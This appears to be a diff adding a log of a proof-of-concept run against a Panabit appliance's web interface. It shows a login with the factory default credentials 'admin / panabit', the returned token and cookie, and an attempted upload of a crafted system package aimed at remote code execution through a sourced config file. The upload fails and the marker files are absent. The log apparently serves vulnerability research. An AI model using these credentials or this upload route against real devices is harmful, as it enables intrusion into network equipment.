@@ -1,0 +1,44 @@
+[web server]
+tcp6       0      0 :::443                  :::*                    LISTEN     
+[factory default credential file /usr/ramdisk/admin/.htpasswd]
+admin:panabit
+/tmp/labcmd/cmd.sh: line 10: base64: command not found
+[package]
+-rw-r--r-- 1 root root 0 Dec 29 08:03 /tmp/poc_syspkt.tgz
+d41d8cd98f00b204e9800998ecf8427e  /tmp/poc_syspkt.tgz
+
+gzip: stdin: unexpected end of file
+tar: Child returned status 1
+tar: Error is not recoverable: exiting now
+=== C1 login: POST /login/user.cgi?action=local_login  (admin / panabit, factory default) ===
+{ "code": 0, "msg": "Auth_OK", "pwleft": 0, "token":"aa3353e13c7ab963d19b47ae77fbcd99"}
+HTTP/1.0 200 OK
+Set-Cookie: pauser_1798501807=paonline_admin_17560_1798502635_c4ec89f56dbe45c29c69cc6b18f4a6fe-443-;Secure=true;Path=/;HTTPOnly
+Set-Cookie: palang=ch;Secure=true;Path=/;
+=== C2 upload: POST /cgi-bin/system/ajax_sys_upload?action=upload_syspkt  (multipart, file=poc_syspkt.tgz) ===
+gzip: stdin: unexpected end of file
+tar: Child returned status 1
+tar: Error is not recoverable: exiting now
+Cache-Control:max-age=1
+X-Content-Type-Options:nosniff
+X-Frame-Options:SAMEORIGIN
+X-Xss-Protection:1;mode=block
+Referrer-Policy: strict-origin-when-cross-origin
+Content-Security-Policy:upgrade-insecure-requests
+Content-Security-Policy:'default-src' 'self' 'unsafe-eval';
+Content-Type:application/json;charset=gb2312
+
+{ "code": 1, "msg": "升级包有问题，UI文件不完整", "data": ""}
+HTTP/1.0 200 OK
+[marker written by the sourced etc/panabit.inf (ajax_sys_upload:190)]
+cat: /tmp/poc_upload_inf_rce.txt: No such file or directory
+cat: /usr/panabit/poc_upload_inf_rce_persistent.txt: No such file or directory
+[staged package /usr/ramdisk/sysupgrade]
+ls: cannot access '/usr/ramdisk/sysupgrade/': No such file or directory
+ls: cannot access '/usr/ramdisk/sysupgrade/*/bin/panaos*': No such file or directory
+ls: cannot access '/usr/ramdisk/sysupgrade/*/etc/panabit.inf': No such file or directory
+[bin/panaos on disk before confirm]
+-rwxr-xr-x 1 root root 3237072 Dec 29 07:49 /usr/panabit/bin/panaos
+-rwxr-xr-x 1 root root 3237072 Dec 29 07:50 /usr/ramdisk/bin/panaos
+c43b655e8266bd0ea1b44a79d1fffad0  /usr/panabit/bin/panaos
+exit=0
